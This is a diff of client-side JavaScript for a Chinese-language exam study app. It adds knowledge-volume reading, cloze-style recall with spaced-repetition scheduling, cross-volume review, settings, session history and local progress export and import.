+    var mixBar = '<div class="volmix"><div><b>' + dueAll + '</b> 条今天到期（' + vols.length + ' 卷合计）</div>' +
+      '<button class="btn-line" data-mix="1"' + (dueAll ? '' : ' disabled') + '>跨卷复习</button></div>';
+    box.innerHTML = mixBar + vols.map(function (v) {
+      var total = volTotal(v), s = volStat(v.id, total);
+      var pct = total ? Math.round(s.done / total * 100) : 0;
+      var dims = v.kind === "points"
+        ? v.stats.sections + " 章 / " + v.stats.items + " 条"
+        : v.stats.articles + " 篇 / " + v.stats.paras + " 段";
+      return '<div class="vol-row">' +
+        '<div><div class="vt"><span class="vkind ' + esc(v.kind) + '">' + esc(v.kind) + '</span><h3>' +
+        esc(v.title) + '</h3></div>' +
+        '<div class="vsub">' + esc(v.kindLabel) + ' · ' + dims + ' · ' + (v.stats.chars || 0) + ' 字 · 录入 ' + esc(v.ingestedAt || "—") + '</div>' +
+        '<div class="vbar"><i style="width:' + pct + '%"></i></div>' +
+        '<div class="vsub">已过 ' + s.done + ' / ' + total + ' · 掌握 ' + s.mast + ' · 今日到期 ' + s.due + '</div></div>' +
+        '<div class="vact">' + (v.local ? '<button class="btn-line del" data-delvol="' + esc(v.id) + '">删</button>' : '') +
+        '<button class="btn-line" data-vol="' + esc(v.id) + '">打开</button></div>' +
+        '</div>';
+    }).join("");
+    var foot = document.getElementById("volFoot");
+    if (foot) foot.textContent = "data/knowledge · " + vols.length + " 卷 · " + (VOL.idx.updated || "");
+    var lb = document.getElementById("volNewBtn");
+    if (lb && !VOL.idx) lb.textContent = "新建一卷";
+  }
+
+  function buildUnits(vol) {
+    var us = [];
+    if (vol.kind === "points") {
+      (vol.sections || []).forEach(function (sec, si) {
+        us.push({ sep: true, kind: "sec", si: si, title: sec.title, paras: sec.preface || [] });
+        (sec.items || []).forEach(function (it) {
+          if (it.sub) { us.push({ sep: true, kind: "sub", si: si, title: it.sub, paras: it.paras || [] }); return; }
+          us.push({ uid: it.id, si: si, sec: sec.title, n: it.n, text: it.text, detail: it.detail || [] });
+        });
+        (sec.notes || []).forEach(function (t, ni) {
+          us.push({ uid: sec.id + "-n" + ni, si: si, sec: sec.title, text: t, detail: [] });
+        });
+      });
+    } else {
+      (vol.articles || []).forEach(function (a, ai) {
+        us.push({ sep: true, kind: "sec", si: ai, title: a.title, paras: a.when ? ["（" + a.when + "）"] : [] });
+        (a.paras || []).forEach(function (p, pi) {
+          us.push({ uid: a.id + "-p" + (pi + 1), si: ai, sec: a.title, text: p, detail: [],
+            nav: p.length < 18 });
+        });
+      });
+    }
+    return us;
+  }
+
+  function openVol(id) {
+    var meta = allVols().filter(function (v) { return v.id === id; })[0];
+    if (!meta) return;
+    if (VOL.vol && VOL.vol.id === id) { showVolStage(); return; }
+    var load = meta.local
+      ? Promise.resolve(localVols().filter(function (v) { return v.id === id; })[0])
+      : volFetch("data/knowledge/" + meta.file);
+    load.then(function (vol) {
+      if (!vol) throw new Error("本机卷已不存在");
+      VOL.vol = vol;
+      VOL.units = buildUnits(vol);
+      VOL.i = 0; VOL.sel = 0; VOL.mode = "read";
+      showVolStage();
+    }).catch(function (e) {
+      alert("这卷读不到：" + e.message);
+    });
+  }
+
+  function showVolStage() {
+    document.getElementById("volStage").hidden = false;
+    document.body.style.overflow = "hidden";
+    renderVolAll();
+  }
+  function hideVolStage() {
+    document.getElementById("volStage").hidden = true;
+    document.body.style.overflow = "";
+    renderVolList();
+  }
+
+  function renderVolAll() {
+    if (!VOL.vol) return;
+    if (VOL.mode === "mix") {
+      document.getElementById("volName").textContent = "跨卷复习";
+      document.getElementById("volProg").textContent = "到期 " + unitsForRecall().length + " 条 / 共 " + MIX.units.length + " 条";
+      Array.prototype.forEach.call(document.querySelectorAll("#volModes .chip"), function (c) {
+        c.classList.remove("on");
+      });
+      document.getElementById("volSide").innerHTML = '<div class="lvlab">涉及 ' + MIX.vols.length + ' 卷</div>';
+      renderVolRecall();
+      return;
+    }
+    document.getElementById("volName").textContent = VOL.vol.title;
+    var total = VOL.units.filter(function (u) { return !u.sep && !u.nav; }).length;
+    var s = volStat(VOL.vol.id, total);
+    document.getElementById("volProg").textContent = "过 " + s.done + " / " + total + " · 掌握 " + s.mast;
+    Array.prototype.forEach.call(document.querySelectorAll("#volModes .chip"), function (c) {
+      c.classList.toggle("on", c.getAttribute("data-vm") === VOL.mode);
+    });
+    renderVolSide();
+    if (VOL.mode === "read") renderVolRead(); else renderVolRecall();
+  }
+
+  function renderVolSide() {
+    var el = document.getElementById("volSide");
+    if (!el) return;
+    var heads = [];
+    VOL.units.forEach(function (u, i) { if (u.sep && u.kind === "sec") heads.push({ u: u, i: i }); });
+    var lvNames = ["轻", "中", "重"];
+    var lvRow = '<div class="lvlab">遮住多少</div><div class="lvrow">' +
+      [1, 2, 3].map(function (l) {
+        return '<button data-lv="' + l + '" class="' + (VOL.level === l ? "on" : "") + '">' + lvNames[l - 1] + '</button>';
+      }).join("") + '</div><div class="lvlab">章节</div>';
+    el.innerHTML = lvRow + heads.map(function (h, n) {
+      return '<button data-sec="' + h.i + '" class="' + (VOL.sel === h.i ? "on" : "") + '">' +
+        '<span class="mono">' + ("0" + (n + 1)).slice(-2) + '</span> ' + esc(h.u.title) + '</button>';
+    }).join("");
+  }
+
+  function renderVolRead() {
+    var out = ['<div class="volmain-in">'], open = false, st = volStore(), vid = VOL.vol.id;
+    VOL.units.forEach(function (u) {
+      if (u.sep && u.kind === "sec") {
+        if (open) out.push('</section>');
+        out.push('<section class="vsec" data-secblock="' + (u.si) + '"><h3>' + esc(u.title) + '</h3>');
+        open = true;
+        (u.paras || []).forEach(function (p) {
+          out.push('<div class="vitem"><div class="vn"></div><div class="vx">' + esc(p) + '</div></div>');
+        });
+      } else if (u.sep) {
+        out.push('<div class="vitem"><div class="vn"></div><div class="vsub-h">' + esc(u.title) + '</div></div>');
+        (u.paras || []).forEach(function (p) {
+          out.push('<div class="vitem"><div class="vn"></div><div class="vsub-d">' + esc(p) + '</div></div>');
+        });
+      } else if (u.nav) {
+        out.push('<div class="vitem"><div class="vn"></div><div class="vsub-h">' + esc(u.text) + '</div></div>');
+      } else {
+        var rec = st[vid + ":" + u.uid];
+        var dot = rec ? (rec.b >= 3 ? '<span class="vdot g"></span>' : '<span class="vdot y"></span>') : '';
+        out.push('<div class="vitem"><div class="vn">' + esc(u.n || "·") + dot + '</div><div><div class="vx">' +
+          esc(u.text) + '</div>');
+        (u.detail || []).forEach(function (d) { out.push('<div class="vd">' + esc(d) + '</div>'); });
+        out.push('</div></div>');
+      }
+    });
+    if (open) out.push('</section>');
+    out.push('</div>');
+    var el = document.getElementById("volMain");
+    el.innerHTML = out.join("");
+    el.scrollTop = 0;
+  }
+
+  function unitsForRecall() {
+    if (VOL.mode === "mix") {
+      var now0 = Date.now(), st0 = volStore();
+      return MIX.units.filter(function (u) {
+        var r = st0[u.vid + ":" + u.uid];
+        return !r || (r.next || 0) <= now0;
+      });
+    }
+    var list = VOL.units.filter(function (u) { return !u.sep && !u.nav; });
+    if (VOL.mode === "due") {
+      var st = volStore(), now = Date.now(), vid = VOL.vol.id;
+      list = list.filter(function (u) {
+        var r = st[vid + ":" + u.uid];
+        return !r || (r.next || 0) <= now;
+      });
+    }
+    return list;
+  }
+
+  function clozeParts(text, level) {
+    var s = String(text || ""), at = -1, base = 26, m;
+    m = s.match(/“([^”]{2,60})”/);
+    if (m) { at = m.index + 1; base = m[0].length - 2; }
+    if (at < 0) { m = s.match(/《([^》]{2,40})》/); if (m) { at = m.index + 1; base = m[0].length - 2; } }
+    if (at < 0) { m = s.match(/\d{4}年/); if (m) { at = m.index; base = m[0].length; } }
+    if (at < 0) { var i1 = s.indexOf("是"); if (i1 > 6 && s.length - i1 > 8) { at = i1 + 1; base = 26; } }
+    if (at < 0) { var i2 = s.indexOf("，"); if (i2 > 6) { at = i2 + 1; base = 28; } }
+    if (at < 0) { at = Math.floor(s.length * 0.55); base = s.length - at; }
+
+    var rest = s.slice(at), stop = rest.indexOf("。");
+    var len = base;
+    if (level === 1) len = Math.min(base, 12);
+    if (level === 3) len = stop > 0 ? stop : Math.min(base, 60);
+    if (stop > 0 && len > stop) len = stop;
+    if (len < 3) len = Math.min(3, rest.length);
+    return cut(s, at, len);
+  }
+  function cut(s, at, len) {
+    return { head: s.slice(0, at), ans: s.slice(at, at + len), tail: s.slice(at + len) };
+  }
+
+  function renderVolRecall() {
+    var el = document.getElementById("volMain");
+    var list = unitsForRecall();
+    if (!list.length) {
+      el.innerHTML = '<div class="volmain-in"><div class="vcounter">这一档没有待记的条目，换「挖空回忆」继续。</div></div>';
+      return;
+    }
+    if (VOL.i < 0 || VOL.i >= list.length) VOL.i = 0;
+    var u = list[VOL.i], c = clozeParts(u.text, VOL.level);
+    var rec = volStore()[VOL.vol.id + ":" + u.uid] || {};
+    var bar = (VOL.mode === "mix" ? "跨卷到期 " : (VOL.mode === "due" ? "今日到期 " : "")) +
+      (VOL.i + 1) + " / " + list.length +
+      " · " + (u.vname ? esc(u.vname) + " · " : "") + esc(u.sec) +
+      (u.n ? " · 第 " + esc(u.n) + " 条" : "") +
+      (rec.b ? " · 已过 " + rec.b + " 档" : "");
+    var out = '<div class="volmain-in"><div class="vcounter">' + bar + '</div>' +
+      '<div class="rc"><div class="rl">先看线索，点开色块对答案</div>' +
+      '<div class="rt">' + esc(c.head) + '<span class="cz" data-ans="1">' + esc(c.ans) + '</span>' + esc(c.tail) + '</div>';
+    if ((u.detail || []).length) {
+      out += '<div class="rk">' + (u.detail || []).map(function (d) { return esc(d); }).join('<br>') + '</div>';
+    }
+    out += '<div class="rj" id="volJudgeRow" hidden>' +
+      '<button class="ok" data-j="ok">记住了</button>' +
+      '<button data-j="meh">有点糊</button>' +
+      '<button class="no" data-j="no">忘了</button>' +
+      '<span class="cap">升档就隔更久再来：1 → 3 → 7 → 21 天</span></div></div></div>';
+    el.innerHTML = out;
+  }
+
+  function judgeUnit(grade) {
+    var list = unitsForRecall();
+    var u = list[VOL.i];
+    if (!u) return;
+    var key = (u.vid || VOL.vol.id) + ":" + u.uid, all = volStore(), r = all[key] || { b: 0, h: 0, m: 0 };
+    if (grade === "ok") { r.b = Math.min(4, (r.b || 0) + 1); r.h = (r.h || 0) + 1; }
+    else if (grade === "no") { r.b = 0; r.m = (r.m || 0) + 1; }
+    else { r.m = (r.m || 0) + 1; }
+    r.next = Date.now() + (BOX_GAP[Math.min(4, r.b || 0)] || 0) * 86400000;
+    all[key] = r;
+    volSave(all);
+    VOL.i = list.length > 1 ? (VOL.i + 1) % list.length : 0;
+    renderVolAll();
+  }
+
+  function bindVolumes() {
+    var list = document.getElementById("volList");
+    if (list) list.addEventListener("click", function (e) {
+      if (e.target.closest("[data-mix]")) { startMixReview(); return; }
+      var d = e.target.closest("[data-delvol]");
+      if (d) {
+        var did = d.getAttribute("data-delvol");
+        if (!confirm("删掉这卷？只删本机这一份，站内内置卷不受影响。")) return;
+        localVolSave(localVols().filter(function (v) { return v.id !== did; }));
+        if (VOL.vol && VOL.vol.id === did) { VOL.vol = null; }
+        renderVolList();
+        return;
+      }
+      var b = e.target.closest("[data-vol]");
+      if (b) openVol(b.getAttribute("data-vol"));
+    });
+    on("volBack", "click", hideVolStage);
+    var modes = document.getElementById("volModes");
+    if (modes) modes.addEventListener("click", function (e) {
+      var c = e.target.closest("[data-vm]");
+      if (!c) return;
+      VOL.mode = c.getAttribute("data-vm");
+      VOL.i = 0;
+      renderVolAll();
+    });
+    var side = document.getElementById("volSide");
+    if (side) side.addEventListener("click", function (e) {
+      var lvb = e.target.closest("[data-lv]");
+      if (lvb) {
+        VOL.level = parseInt(lvb.getAttribute("data-lv"), 10) || 2;
+        renderVolSide();
+        if (VOL.mode !== "read") renderVolRecall();
+        return;
+      }
+      var b = e.target.closest("[data-sec]");
+      if (!b) return;
+      var pos = parseInt(b.getAttribute("data-sec"), 10);
+      VOL.sel = pos;
+      renderVolSide();
+      if (VOL.mode === "read") {
+        var blk = document.querySelector('[data-secblock="' + (VOL.units[pos].si) + '"]');
+        if (blk) blk.scrollIntoView({ block: "start" });
+      } else {
+        var si = VOL.units[pos].si, list2 = unitsForRecall();
+        for (var i = 0; i < list2.length; i++) {
+          if (list2[i].si === si) { VOL.i = i; break; }
+        }
+        renderVolRecall();
+      }
+    });
+    var main = document.getElementById("volMain");
+    if (main) main.addEventListener("click", function (e) {
+      var cz = e.target.closest(".cz");
+      if (cz) {
+        cz.classList.add("on");
+        var row = document.getElementById("volJudgeRow");
+        if (row) row.hidden = false;
+        return;
+      }
+      var j = e.target.closest("[data-j]");
+      if (j) judgeUnit(j.getAttribute("data-j"));
+    });
+  }
+
+  /* ---------- 事件 ---------- */
+  function on(id, ev, fn) {
+    var el = document.getElementById(id);
+    if (el) el.addEventListener(ev, fn);
+  }
+
+  function markModes() {
+    Array.prototype.forEach.call(document.querySelectorAll(".modes .chip"), function (c) {
+      c.classList.toggle("on", c.getAttribute("data-mode") === S.mode);
+    });
+  }
+
+  on("startMain", "click", function () { openDrill("hcia", "seq"); });
+  on("startHard", "click", function () { openDrill("hcia", "hard"); });
+  on("startToday", "click", openToday);
+  on("openSearch", "click", function (e) { if (e) e.preventDefault(); openSearch(); });
+  on("sGo", "click", runSearch);
+  (function () {
+    var inp = document.getElementById("sInput");
+    if (!inp) return;
+    inp.addEventListener("keydown", function (e) {
+      if (e.key === "Enter") { e.preventDefault(); runSearch(); }
+    });
+    var tm = null;
+    inp.addEventListener("input", function () {
+      clearTimeout(tm);
+      tm = setTimeout(runSearch, 140);
+    });
+    ["sScope", "sType"].forEach(function (id) {
+      var el = document.getElementById(id);
+      if (el) el.addEventListener("change", runSearch);
+    });
+  })();
+
+  /* 快捷键：Ctrl/Cmd+K 直接搜题，/ 也可（避免在输入框里触发） */
+  document.addEventListener("keydown", function (e) {
+    var tag = (e.target && e.target.tagName || "").toLowerCase();
+    var typing = tag === "input" || tag === "textarea" || tag === "select" || (e.target && e.target.isContentEditable);
+    if ((e.key === "k" || e.key === "K") && (e.ctrlKey || e.metaKey)) {
+      e.preventDefault(); openSearch(); return;
+    }
+    if (e.key === "/" && !typing) { e.preventDefault(); openSearch(); }
+  });
+
+  on("expProg", "click", function () {
+    var blob = new Blob([JSON.stringify({ v: 2, at: new Date().toISOString(), data: store }, null, 2)], { type: "application/json" });
+    var a = document.createElement("a");
+    a.href = URL.createObjectURL(blob);
+    a.download = "tiku-progress-" + new Date().toISOString().slice(0, 10) + ".json";
+    a.click();
+    setTimeout(function () { URL.revokeObjectURL(a.href); }, 2000);
+  });
+  on("impProg", "click", function () { document.getElementById("progFile").click(); });
+  on("progFile", "change", function () {
+    var f = document.getElementById("progFile").files[0];
+    if (!f) return;
+    var fr = new FileReader();
+    fr.onload = function () {
+      var d = null;
+      try {
+        var j = JSON.parse(String(fr.result || "{}"));
+        d = j.data || j;
+      } catch (e) { d = null; }
+      if (!d || typeof d !== "object" || !d.ans) { msg("这份文件不是进度备份"); return; }
+      if (!window.confirm("用这份进度覆盖本机记录？自建题库也会一并替换。")) { return; }
+      store.ans = d.ans || {};
+      store.wrong = d.wrong || [];
+      store.mark = d.mark || [];
+      store.cache = d.cache || {};
+      store.custom = d.custom || [];
+      store.wrongAt = d.wrongAt || {};
+      store.sched = d.sched || {};
+      persist();
+      renderBanks();
+      msg("已导入进度：已答 " + Object.keys(store.ans).length + " 题，自建题库 " + store.custom.length + " 套");
+    };
+    fr.readAsText(f, "utf-8");
+  });
+
+  on("reviewAll", "click", function () { openReview(allItems(), "全部题库"); });
+  on("reportAll", "click", function () { openReport(allItems(), "全部题库"); });
+  on("paperAll", "click", function () { openPaper(allItems(), "全部题库", "card"); });
+  on("setAll", "click", openSettings);
+  on("setBtn", "click", openSettings);
+
+  function openSettings() {
+    renderSettings();
+    openOverlay("setOv");
+  }
+  function renderSettings() {
+    Array.prototype.forEach.call(document.querySelectorAll("[data-set-read]"), function (b) {
+      b.classList.toggle("on", b.getAttribute("data-set-read") === SET.read);
+    });
+    Array.prototype.forEach.call(document.querySelectorAll("[data-set-size]"), function (b) {
+      b.classList.toggle("on", b.getAttribute("data-set-size") === SET.size);
+    });
+    Array.prototype.forEach.call(document.querySelectorAll("[data-set-density]"), function (b) {
+      b.classList.toggle("on", b.getAttribute("data-set-density") === SET.density);
+    });
+    Array.prototype.forEach.call(document.querySelectorAll("[data-set-accent]"), function (b) {
+      b.classList.toggle("on", b.getAttribute("data-set-accent") === SET.accent);
+    });
+    Array.prototype.forEach.call(document.querySelectorAll("[data-set-el]"), function (b) {
+      b.classList.toggle("on", SET[b.getAttribute("data-set-el")] === b.getAttribute("data-val"));
+    });
+    var color = document.getElementById("setColor");
+    if (color) color.value = SET.custom;
+    var dot = document.getElementById("setColorDot");
+    if (dot) dot.style.background = SET.custom;
+    var tags = document.getElementById("setTags");
+    if (tags) tags.checked = SET.tags;
+    Array.prototype.forEach.call(document.querySelectorAll("[data-set-next]"), function (b) {
+      b.classList.toggle("on", String(SET.autoNext) === b.getAttribute("data-set-next"));
+    });
+    var quick = document.getElementById("setQuick");
+    if (quick) quick.checked = !!SET.quickPick;
+    Array.prototype.forEach.call(document.querySelectorAll("[data-set-ansmode]"), function (b) {
+      b.classList.toggle("on", SET.ansMode === b.getAttribute("data-set-ansmode"));
+    });
+    var lean = document.getElementById("setLean");
+    if (lean) lean.checked = !!SET.lean;
+  }
+  function refreshReading() {
+    if (!document.getElementById("stage").hidden && S.items.length) {
+      if ((S.bank || "").indexOf("case:") === 0) renderBankBar(S.bank.slice(5));
+      renderQ();
+    }
+    if (!document.getElementById("paperOv").hidden) renderPaper();
+  }
+  document.getElementById("setOv").addEventListener("click", function (e) {
+    var b = e.target.closest ? e.target.closest("[data-set-read],[data-set-size],[data-set-density],[data-set-accent],[data-set-el],[data-set-next],[data-set-ansmode]") : null;
+    if (!b) return;
+    if (b.hasAttribute("data-set-ansmode")) {
+      SET.ansMode = b.getAttribute("data-set-ansmode");
+      applyAnsMode();
+    }
+    if (b.hasAttribute("data-set-next")) SET.autoNext = b.getAttribute("data-set-next");
+    if (b.hasAttribute("data-set-read")) SET.read = b.getAttribute("data-set-read");
+    if (b.hasAttribute("data-set-size")) SET.size = b.getAttribute("data-set-size");
+    if (b.hasAttribute("data-set-density")) SET.density = b.getAttribute("data-set-density");
+    if (b.hasAttribute("data-set-accent")) SET.accent = b.getAttribute("data-set-accent");
+    if (b.hasAttribute("data-set-el")) SET[b.getAttribute("data-set-el")] = b.getAttribute("data-val");
+    saveSet();
+    renderSettings();
+    renderAutoNextBtn();
+    refreshReading();
+  });
+  on("setColor", "input", function () {
+    SET.accent = "custom";
+    SET.custom = document.getElementById("setColor").value;
+    saveSet();
+    renderSettings();
+    refreshReading();
+  });
+  on("setTags", "change", function () {
+    SET.tags = document.getElementById("setTags").checked;
+    saveSet();
+  });
+  on("setQuick", "change", function () {
+    SET.quickPick = document.getElementById("setQuick").checked;
+    saveSet();
+    flashNav(SET.quickPick ? "单选 / 判断 点选即判已开" : "单选 / 判断 点选即判已关，改回选完点「提交答案」");
+  });
+  on("setLean", "change", function () {
+    SET.lean = document.getElementById("setLean").checked;
+    S.metaOpen = false;
+    saveSet();
+    S.metaOpen = !SET.lean;
+    refreshReading();
+    flashNav(SET.lean ? "简洁界面已开：标签收进「⋯」" : "简洁界面已关：标签全部展开");
+  });
+  on("setReset", "click", function () {
+    SET.read = "lean"; SET.size = "m"; SET.density = "md"; SET.accent = "green"; SET.tags = true;
+    SET.q = "plain"; SET.right = "full"; SET.ans = "solid"; SET.exp = "normal"; SET.custom = "#0E5A46";
+    SET.autoNext = "1.5"; SET.quickPick = true;
+    SET.ansMode = "doc"; SET.lean = true;
+    applyAnsMode();
+    saveSet();
+    renderSettings();
+    renderAutoNextBtn();
+    refreshReading();
+  });
+  on("paperBtn", "click", function () { openPaper(paperScope(), paperTitle(), "card"); });
+  on("memBtn", "click", function () {
+    if (!S.items.length) { flashNav("先进入一套题库"); return; }
+    openMem(S.items, S.i, document.getElementById("stageBank").textContent);
+  });
+  /* 做过的场次：单条删、撤回、按题清记录 */
+  on("histBtn", "click", function () { renderHist(); openOverlay("histOv"); });
+  document.getElementById("histOv").addEventListener("click", function (e) {
+    var b = e.target.closest ? e.target.closest("[data-hdel]") : null;
+    if (!b) return;
+    var id = b.getAttribute("data-hdel"), idx = -1;
+    for (var i = 0; i < store.hist.length; i++) { if (store.hist[i].id === id) idx = i; }
+    if (idx < 0) return;
+    store.histUndo = store.hist.splice(idx, 1)[0];
+    persist();
+    renderHist();
+    flashNav("删掉 1 场，点「撤回刚才删掉的一条」可以找回");
+  });
+  on("histUndo", "click", function () {
+    if (!store.histUndo) return;
+    store.hist.unshift(store.histUndo);
+    store.histUndo = null;
+    persist(); renderHist();
+    flashNav("已撤回，那场记录回来了");
+  });
+  on("histClear", "click", function () {
+    store.hist = []; store.histUndo = null;
+    persist(); renderHist();
+    flashNav("场次记录已清空；答题、错题、排期都没动");
+  });
+  on("histQdel", "click", function () {
+    var el = document.getElementById("histQid");
+    var v = el ? parseInt(String(el.value).trim(), 10) : NaN;
+    if (!v) { flashNav("先填题号：题干右下角 # 后面那串数字"); return; }
+    var n = 0;
+    ["ans", "sched", "wrongAt", "cache"].forEach(function (k) {
+      if (store[k] && store[k][v] !== undefined) { delete store[k][v]; n++; }
+    });
+    var w0 = store.wrong.length, m0 = store.mark.length;
+    store.wrong = store.wrong.filter(function (x) { return x !== v; });
+    store.mark = store.mark.filter(function (x) { return x !== v; });
+    n += (w0 - store.wrong.length) + (m0 - store.mark.length);
+    persist();
+    if (el) el.value = "";
+    if (S.items.length) { renderQ(); renderSheet(); renderProgress(); }
+    flashNav(n ? "已清掉 #" + v + " 的记录（" + n + " 处）" : "#" + v + " 本来就没有记录");
+  });
+  Array.prototype.forEach.call(document.querySelectorAll("#paperOv [data-pptab]"), function (b) {
+    b.addEventListener("click", function () { PP.mode = b.getAttribute("data-pptab"); PP.undoOnly = false; PP.ri = 0; renderPaper(); });
+  });
+  on("ppStart", "click", function () {
+    if (!PP.items.length) return;
+    closeOverlay("paperOv");
+    openDrill("all", "seq", PP.items, PP.title);
+  });
+  on("ppUndo", "click", function () { PP.undoOnly = !PP.undoOnly; PP.filter = PP.undoOnly ? "undo" : "all"; renderPaper(); });
+  on("ppWrong", "click", paperDrillWrong);
+  on("toolsBtn", "click", function () { openOverlay("toolsOv"); });
+  document.getElementById("toolsOv").addEventListener("click", function (e) {
+    var b = e.target.closest ? e.target.closest("[data-tool]") : null;
+    if (!b) return;
+    var tool = b.getAttribute("data-tool");
+    closeOverlay("toolsOv");
+    var title = document.getElementById("stageBank").textContent || "当前题库";
+    if (tool === "paper") openPaper(paperScope(), paperTitle(), "card");
+    else if (tool === "settings") openSettings();
+    else if (tool === "mem") { if (!S.items.length) { flashNav("先进入一套题库"); return; } openMem(S.items, S.i, title); }
+    else if (tool === "recite") {
+      if (!S.items.length) { flashNav("先进入一套题库"); return; }
+      S.recite = true;
+      document.getElementById("reciteBtn").textContent = "退出速记模式";
+      renderQ();
+    }
+    else if (tool === "review") openReview(S.items.length ? S.items : allItems(), title);
+    else if (tool === "report") openReport(S.items.length ? S.items : allItems(), title);
+    else if (tool === "hist") { renderHist(); openOverlay("histOv"); }
+    else if (tool === "search") {
+      var sc0 = "all";
+      if (S.bank.indexOf("case:") === 0) {
+        sc0 = (S.sub && S.sub !== "all") ? ("bank:" + S.sub) : ("case:" + S.bank.slice(5));
+      } else if (S.bank && S.bank !== "all") {
+        sc0 = "bank:" + S.bank;
+      }
+      openSearch(sc0);
+    }
+    else if (tool === "export") document.getElementById("exportBtn").click();
+    else if (tool === "reset") document.getElementById("resetBtn").click();
+  });
+  on("memPrev", "click", function () { memGo(-1); });
+  on("memNext", "click", function () { memGo(1); });
+  on("memVeil", "click", function () { MEM.veil = !MEM.veil; renderMem(); });
+  on("reviewBtn", "click", function () { openReview(S.items, document.getElementById("stageBank").textContent); });
+  on("reportBtn", "click", function () { openReport(S.items, document.getElementById("stageBank").textContent); });
+  Array.prototype.forEach.call(document.querySelectorAll(".overlay"), function (ov) {
+    ov.addEventListener("click", function (e) { if (e.target === ov) closeOverlay(ov.id); });
+  });
+  Array.prototype.forEach.call(document.querySelectorAll("[data-close]"), function (b) {
+    b.addEventListener("click", function () { closeOverlay(b.getAttribute("data-close")); });
+  });
+  on("rpCopy", "click", function () {
+    var btn = document.getElementById("rpCopy");
+    var done = function () { btn.textContent = "已复制"; setTimeout(function () { btn.textContent = "复制总结文本"; }, 1600); };
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(RP_TEXT).then(done).catch(done);
+    } else { done(); }
+  });
+  on("closeStage", "click", closeDrill);
+  on("prevBtn", "click", function () { go(-1); });
+  on("nextBtn", "click", function () { go(1); });
+  on("submitBtn", "click", submit);
+  on("ghostBtn", "click", function () {
+    S.ghosted = !S.ghosted;
+    document.getElementById("ghostBtn").textContent = S.ghosted ? "还原题干" : "遮题回忆";
+    document.getElementById("stem").className = "stem" + (S.ghosted ? " ghost" : "");
+    if (S.ghosted) setTimeout(function () {
+      if (S.ghosted) {
+        var s = document.getElementById("stem");
+        if (s) s.classList.add("ghost");
+      }
+    }, 260);
+  });
+  on("markBtn", "click", function () {
+    var q = S.items[S.i];
+    if (!q) return;
+    var i = store.mark.indexOf(q.id);
+    if (i > -1) store.mark.splice(i, 1); else store.mark.push(q.id);
+    persist(); renderQ(); renderSheet();
+  });
+  on("qaBtn", "click", function () {
+    S.qa = !S.qa;
+    document.getElementById("qaBtn").textContent = S.qa ? "回到答题卡" : "答案速查表";
+    renderSheet();
+  });
+  on("reciteBtn", "click", function () {
+    S.recite = !S.recite;
+    document.getElementById("reciteBtn").textContent = S.recite ? "退出速记模式" : "速记扫读模式";
+    renderQ();
+  });
+  on("resetBtn", "click", function () {
+    if (!window.confirm("清空本机的做题记录、错题和标记？导入的自建题库保留。")) return;
+    store.wrong = []; store.mark = []; store.ans = {}; store.cache = {}; store.wrongAt = {}; store.sched = {};
+    store.hist = []; store.histUndo = null;
+    S.draft = {};
+    persist(); renderAll(); renderPlan();
+  });
+  on("exportBtn", "click", function () {
+    var list = Q.filter(function (q) { return store.wrong.indexOf(q.id) > -1; });
+    if (!list.length) { flashNav("还没有错题"); return; }
+    var blob = new Blob([JSON.stringify(list, null, 2)], { type: "application/json" });
+    var a = document.createElement("a");
+    a.href = URL.createObjectURL(blob);
+    a.download = "wrong-" + new Date().toISOString().slice(0, 10) + ".json";
+    a.click();
+    setTimeout(function () { URL.revokeObjectURL(a.href); }, 2000);
+  });
+
+  Array.prototype.forEach.call(document.querySelectorAll(".modes .chip"), function (c) {
+    c.addEventListener("click", function () {
+      var m = c.getAttribute("data-mode");
+      if (m === "all") {
+        openDrill("all", "seq");
+        S.mode = "all";
+        markModes();
+        return;
+      }
+      openDrill(S.bank, m);
+      markModes();
+      if (hdNarrow()) setHdMin(true, false);
+    });
+  });
+
+  /* 自动判对错 + 分库切换 + 知识脑图 的绑定 */
+  (function bindJudgeBankMind() {
+    var an = document.getElementById("autoNextBtn");
+    if (an) { an.addEventListener("click", cycleAutoNext); renderAutoNextBtn(); }
+
+    var bar = document.getElementById("bankBar");
+    if (bar) bar.addEventListener("click", function (ev) {
+      var b = ev.target.closest ? ev.target.closest(".bkchip") : null;
+      if (!b) return;
+      switchSub(b.getAttribute("data-sub"));
+      if (hdNarrow()) setHdMin(true, false);
+    });
+
+    /* 顶栏题型条：点哪种就只抽那种，成一整套连着做 */
+    var tbar = document.getElementById("typeBar");
+    if (tbar) tbar.addEventListener("click", function (ev) {
+      var b = ev.target.closest ? ev.target.closest(".bkchip") : null;
+      if (!b) return;
+      applyType(b.getAttribute("data-qt"));
+      if (hdNarrow()) setHdMin(true, false);
+    });
+
+    var mb = document.getElementById("mindBtn");
+    if (mb) mb.addEventListener("click", openMind);
+    var mback = document.getElementById("mindBack");
+    if (mback) mback.addEventListener("click", closeMind);
+    Array.prototype.forEach.call(document.querySelectorAll("#mindStage .chip[data-mdepth]"), function (c) {
+      c.addEventListener("click", function () {
+        MIND.depth = parseInt(c.getAttribute("data-mdepth"), 10) || 2;
+        Array.prototype.forEach.call(document.querySelectorAll("#mindStage .chip[data-mdepth]"), function (x) {
+          x.classList.toggle("on", x === c);
+        });
+        renderMind();
+      });
+    });
+    var ms = document.getElementById("mindSvgBtn");
+    if (ms) ms.addEventListener("click", mindExportSvg);
+    var mp = document.getElementById("mindPngBtn");
+    if (mp) mp.addEventListener("click", mindExportPng);
+  })();
+
+  function markTypes() {
+    var cur = S.type || "all";    Array.prototype.forEach.call(document.querySelectorAll(".tfilters .chip"), function (x) {
+      x.classList.toggle("on", x.getAttribute("data-qt") === cur);
+    });
+  }
+
+  Array.prototype.forEach.call(document.querySelectorAll(".tfilters .chip"), function (c) {
+    c.addEventListener("click", function () { applyType(c.getAttribute("data-qt")); });
+  });
+
+  Array.prototype.forEach.call(document.querySelectorAll(".side-filters .chip"), function (c) {
+    c.addEventListener("click", function () {
+      var f = c.getAttribute("data-filter");
+      Array.prototype.forEach.call(document.querySelectorAll(".side-filters .chip"), function (x) { x.classList.remove("on"); });
+      c.classList.add("on");
+      for (var i = 0; i < S.items.length; i++) {
+        var q = S.items[i], rec = store.ans[q.id];
+        var hit = f === "all" ||
+          (f === "undo" && !rec) ||
+          (f === "wrong" && isWrongNow(q)) ||
+          (f === "right" && isMastered(q)) ||
+          (f === "mark" && store.mark.indexOf(q.id) > -1);
+        if (hit) { S.i = i; S.ghosted = false; renderQ(); renderSheet(); renderProgress(); return; }
+      }
+      flashNav("没有符合筛选的题");
+    });
+  });
+
